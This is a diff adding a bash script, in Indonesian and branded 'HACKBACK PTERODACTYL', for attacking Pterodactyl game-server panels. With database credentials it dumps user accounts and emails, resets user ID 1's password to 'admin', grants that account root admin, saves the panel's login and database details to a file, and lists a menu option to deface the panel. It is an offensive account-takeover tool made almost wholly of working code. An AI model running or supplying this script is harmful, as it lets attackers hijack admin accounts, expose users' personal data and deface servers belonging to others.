+                echo -e "${WHITE}║${NC}"
+                echo -e "${WHITE}╚════════════════════════════════════════════════════╝${NC}"
+                
+                # Set variables untuk info panel
+                USERNAME_PANEL="$USERNAME1"
+                USER_ID_PANEL="$ID1"
+                
+            else
+                echo -e "${RED}${CROSS} User ID 1 tidak ditemukan!${NC}"
+            fi
+            
+            # ==========================================
+            # GET INFO USER LAINNYA
+            # ==========================================
+            echo -e "\n${CYAN}${USER} INFORMASI USER PANEL${NC}"
+            echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+            
+            # Total Users
+            TOTAL_USERS=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM users" 2>/dev/null | tail -n +2)
+            TOTAL_ADMIN=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM users WHERE root_admin = 1" 2>/dev/null | tail -n +2)
+            
+            echo -e "${GREEN}Total Users:${NC} $TOTAL_USERS"
+            echo -e "${GREEN}Total Admin:${NC} $TOTAL_ADMIN"
+            
+            # 5 User Teratas
+            echo -e "\n${YELLOW}5 User Teratas (by ID):${NC}"
+            mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT id, username, email, root_admin FROM users ORDER BY id LIMIT 5" 2>/dev/null | column -t
+            
+            # ==========================================
+            # INFO SERVER
+            # ==========================================
+            echo -e "\n${PURPLE}${SERVER} INFORMASI SERVER PANEL${NC}"
+            echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+            
+            TOTAL_SERVERS=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM servers" 2>/dev/null | tail -n +2)
+            TOTAL_NODES=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM nodes" 2>/dev/null | tail -n +2)
+            TOTAL_ALLOCATIONS=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM allocations" 2>/dev/null | tail -n +2)
+            TOTAL_EGGS=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT COUNT(*) FROM eggs" 2>/dev/null | tail -n +2)
+            
+            echo -e "${GREEN}Total Servers:${NC} $TOTAL_SERVERS"
+            echo -e "${GREEN}Total Nodes:${NC} $TOTAL_NODES"
+            echo -e "${GREEN}Total Allocations:${NC} $TOTAL_ALLOCATIONS"
+            echo -e "${GREEN}Total Eggs:${NC} $TOTAL_EGGS"
+            
+        else
+            echo -e "\n${RED}${CROSS} Tidak bisa terhubung ke database!${NC}"
+        fi
+    fi
+    
+    # ==========================================
+    # RINGKASAN INFO PANEL
+    # ==========================================
+    echo -e "\n${GREEN}╔════════════════════════════════════════════════════════════════╗${NC}"
+    echo -e "${GREEN}║              RINGKASAN INFORMASI PANEL                         ║${NC}"
+    echo -e "${GREEN}╠════════════════════════════════════════════════════════════════╣${NC}"
+    echo -e "${GREEN}║${NC}                                                                ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}  ${GLOBE} URL PANEL      : ${YELLOW}$URL_PANEL${NC}                         ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}  ${USER} USERNAME PANEL : ${CYAN}$USERNAME_PANEL${NC}                           ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}  ${ID} USER ID        : ${GREEN}$USER_ID_PANEL${NC}                               ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}  ${CROWN} STATUS ADMIN   : ${GREEN}YES (ID 1)${NC}                             ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}  ${PASSWORD} DEFAULT PASS  : ${YELLOW}admin${NC} (sudah direset)                 ${GREEN}║${NC}"
+    echo -e "${GREEN}║${NC}                                                                ${GREEN}║${NC}"
+    echo -e "${GREEN}╚════════════════════════════════════════════════════════════════╝${NC}"
+    
+    # ==========================================
+    # SAVE INFO TO FILE
+    # ==========================================
+    INFO_FILE="panel_info_$(date +%Y%m%d_%H%M%S).txt"
+    
+    cat > "$INFO_FILE" << EOF
+====================================
+HACKBACK PTERODACTYL - INFO PANEL
+====================================
+Tanggal: $(date)
+====================================
+
+[URL PANEL]
+$URL_PANEL
+
+[USER PANEL]
+Username: $USERNAME_PANEL
+User ID: $USER_ID_PANEL
+Password: admin (sudah direset)
+Status: Admin
+
+[DATABASE]
+Host: $DB_HOST
+Port: $DB_PORT
+Name: $DB_NAME
+User: $DB_USER
+Password: [HIDDEN]
+
+[SERVER STATS]
+Total Users: $TOTAL_USERS
+Total Admin: $TOTAL_ADMIN
+Total Servers: $TOTAL_SERVERS
+Total Nodes: $TOTAL_NODES
+
+====================================
+EOF
+    
+    echo -e "\n${GREEN}${CHECK} Informasi disimpan ke: ${YELLOW}$INFO_FILE${NC}"
+}
+
+# ==============================================
+# FUNGSI RESET PASSWORD ID 1
+# ==============================================
+reset_password_id1() {
+    echo -e "\n${YELLOW}${PASSWORD} MERESET PASSWORD USER ID 1...${NC}"
+    
+    NEW_PASSWORD="admin"
+    
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        
+        # Cek apakah user ID 1 ada
+        CHECK_USER=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT id FROM users WHERE id = 1" 2>/dev/null | tail -n +2)
+        
+        if [ -n "$CHECK_USER" ]; then
+            # Generate password hash menggunakan bcrypt (format Laravel)
+            # Alternatif: menggunakan php artisan atau langsung bcrypt
+            
+            # Method 1: Menggunakan PHP (jika tersedia)
+            if command -v php >/dev/null 2>&1; then
+                PASSWORD_HASH=$(php -r "echo password_hash('$NEW_PASSWORD', PASSWORD_BCRYPT);" 2>/dev/null)
+            else
+                # Fallback: generate hash sederhana (tidak direkomendasikan untuk production)
+                # Tapi untuk Pterodactyl, harus pakai bcrypt
+                echo -e "${RED}${CROSS} PHP tidak ditemukan! Tidak bisa generate bcrypt hash.${NC}"
+                echo -e "${YELLOW}Mencoba method alternatif...${NC}"
+                
+                # Coba deteksi apakah ada artisan
+                if [ -f "$PTERO_DIR/artisan" ]; then
+                    cd "$PTERO_DIR"
+                    PASSWORD_HASH=$(php artisan tinker --execute="echo bcrypt('$NEW_PASSWORD');" 2>/dev/null | grep -o '\$2y\$.*' | head -1)
+                else
+                    echo -e "${RED}Gagal mereset password. Pastikan PHP terinstall.${NC}"
+                    return 1
+                fi
+            fi
+            
+            if [ -n "$PASSWORD_HASH" ]; then
+                # Update password di database
+                mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "UPDATE users SET password = '$PASSWORD_HASH' WHERE id = 1" 2>/dev/null
+                
+                if [ $? -eq 0 ]; then
+                    echo -e "${GREEN}${CHECK} PASSWORD USER ID 1 BERHASIL DI RESET!${NC}"
+                    echo -e "${GREEN}${PASSWORD} Password baru: ${YELLOW}admin${NC}"
+                    
+                    # Update juga root_admin jadi 1
+                    mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "UPDATE users SET root_admin = 1 WHERE id = 1" 2>/dev/null
+                    echo -e "${GREEN}${CROWN} User ID 1 sekarang adalah SUPER ADMIN!${NC}"
+                    
+                    # Tampilkan info login
+                    echo -e "\n${WHITE}╔════════════════════════════════════════════════════╗${NC}"
+                    echo -e "${WHITE}║              INFO LOGIN PANEL                       ║${NC}"
+                    echo -e "${WHITE}╠════════════════════════════════════════════════════╣${NC}"
+                    echo -e "${WHITE}║${NC}"
+                    echo -e "${WHITE}║  ${GLOBE} URL    : ${CYAN}$URL_PANEL${NC}"
+                    echo -e "${WHITE}║  ${USER} Username: ${GREEN}$USERNAME1${NC}"
+                    echo -e "${WHITE}║  ${PASSWORD} Password: ${YELLOW}admin${NC}"
+                    echo -e "${WHITE}║${NC}"
+                    echo -e "${WHITE}╚════════════════════════════════════════════════════╝${NC}"
+                else
+                    echo -e "${RED}${CROSS} Gagal update password!${NC}"
+                fi
+            else
+                echo -e "${RED}${CROSS} Gagal generate hash password!${NC}"
+            fi
+        else
+            echo -e "${RED}${CROSS} User ID 1 tidak ditemukan dalam database!${NC}"
+        fi
+    else
+        echo -e "${RED}${CROSS} Informasi database tidak lengkap!${NC}"
+    fi
+}
+
+# ==============================================
+# MAIN MENU
+# ==============================================
+show_menu() {
+    echo ""
+    echo -e "${WHITE}╔════════════════════════════════════════════════════════════════════════════╗${NC}"
+    echo -e "${WHITE}║                         PILIHAN MENU                                        ║${NC}"
+    echo -e "${WHITE}╠════════════════════════════════════════════════════════════════════════════╣${NC}"
+    echo -e "${WHITE}║                                                                            ║${NC}"
+    echo -e "${WHITE}║  ${GREEN}[1]${NC} ${GLOBE} GET INFO PANEL LENGKAP + AUTO ID 1                    ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${CYAN}[2]${NC} ${USER} GET USER INFO (MANUAL)                                 ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${PURPLE}[3]${NC} ${SERVER} GET SERVER INFO                                     ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${YELLOW}[4]${NC} ${DATABASE} GET DATABASE INFO                                 ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${BLUE}[5]${NC} ${FILE} SAVE INFO TO FILE                                      ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${RED}[6]${NC} ${CROWN} MAKE ID 1 SUPER ADMIN                                  ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${PURPLE}[7]${NC} ${PASSWORD} RESET PASSWORD ID 1 (NEW: admin)                 ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${GREEN}[8]${NC} ${FIRE} AUTO GET ID 1 + RESET PASSWORD (ALL IN ONE)           ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${RED}[9]${NC} ${SKULL} DEFACE PTERODACTYL (HENGKER STYLE)                     ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${YELLOW}[10]${NC} ${GEAR} RESTORE DEFACE (KEMBALIKAN NORMAL)                    ${WHITE}║${NC}"
+    echo -e "${WHITE}║  ${RED}[0]${NC} 🚪 KELUAR                                                     ${WHITE}║${NC}"
+    echo -e "${WHITE}║                                                                            ║${NC}"
+    echo -e "${WHITE}╚════════════════════════════════════════════════════════════════════════════╝${NC}"
+    echo ""
+    echo -ne "${YELLOW}➤ Pilih menu [0-10]: ${NC}"
+}
+
+# Function: Get user info manual
+get_user_manual() {
+    echo -ne "${CYAN}Masukkan ID User: ${NC}"
+    read user_id
+    
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT id, uuid, username, email, name_first, name_last, root_admin, created_at FROM users WHERE id = $user_id" 2>/dev/null | column -t
+    else
+        echo -e "${RED}${CROSS} Tidak bisa konek database!${NC}"
+    fi
+}
+
+# Function: Get server info
+get_server_info() {
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        echo -e "\n${CYAN}Informasi Server:${NC}"
+        mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SELECT id, name, node_id, owner_id, egg_id, memory, cpu, disk FROM servers LIMIT 10" 2>/dev/null | column -t
+    else
+        echo -e "${RED}${CROSS} Tidak bisa konek database!${NC}"
+    fi
+}
+
+# Function: Get database info
+get_database_info() {
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        echo -e "\n${CYAN}Informasi Database:${NC}"
+        echo -e "Host: $DB_HOST"
+        echo -e "Port: $DB_PORT"
+        echo -e "Database: $DB_NAME"
+        echo -e "User: $DB_USER"
+        
+        # Show tables
+        echo -e "\n${YELLOW}Daftar Tabel:${NC}"
+        mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "SHOW TABLES" 2>/dev/null | column -t
+    else
+        echo -e "${RED}${CROSS} Tidak bisa konek database!${NC}"
+    fi
+}
+
+# Function: Save info to file
+save_info_file() {
+    get_panel_info > /dev/null 2>&1
+    # File sudah dibuat di function get_panel_info
+}
+
+# Function: Make ID 1 super admin
+make_id1_admin() {
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "UPDATE users SET root_admin = 1 WHERE id = 1" 2>/dev/null
+        echo -e "${GREEN}${CHECK} ID 1 telah dijadikan SUPER ADMIN!${NC}"
+    else
+        echo -e "${RED}${CROSS} Tidak bisa konek database!${NC}"
+    fi
+}
+
+# Function: Auto get ID 1 and reset password
+auto_get_and_reset() {
+    echo -e "\n${GREEN}${FIRE} AUTO GET ID 1 + RESET PASSWORD ${FIRE}${NC}"
+    echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    
+    # Panggil fungsi reset password
+    reset_password_id1
+}
+
+# Main function
+main() {
+    # Tampilkan animasi welcome dulu
+    show_welcome
+    
+    show_header
+    
+    # Auto get info panel saat startup
+    get_panel_info
+    
+    # Menu loop
+    while true; do
+        show_menu
+        read choice
+        
+        case $choice in
+            1)
+                get_panel_info
+                ;;
+            2)
+                get_user_manual
+                ;;
+            3)
+                get_server_info
+                ;;
+            4)
+                get_database_info
+                ;;
+            5)
+                save_info_file
+                ;;
+            6)
+                make_id1_admin
+                ;;
+            7)
+                reset_password_id1
+                ;;
+            8)
+                auto_get_and_reset
+                ;;
+            9)
+                deface_pterodactyl
+                ;;
+            10)
+                restore_deface
+                ;;
+            0)
+                echo -e "\n${GREEN}Thanks for using Hackback Info Edition!${NC}"
+                echo -e "${CYAN}Telegram: @fortexz${NC}"
+                echo -e "${RED}Subscribe channel Fortexz OnePiece!${NC}\n"
+                exit 0
+                ;;
+            *)
+                echo -e "${RED}Pilihan tidak valid!${NC}"
+                ;;
+        esac
+        
+        echo ""
+        echo -ne "${CYAN}Tekan Enter untuk melanjutkan...${NC}"
+        read
+        clear
+        show_header
+        get_panel_info > /dev/null 2>&1  # Auto refresh info di background
+    done
+}
+
+# Run main
+main
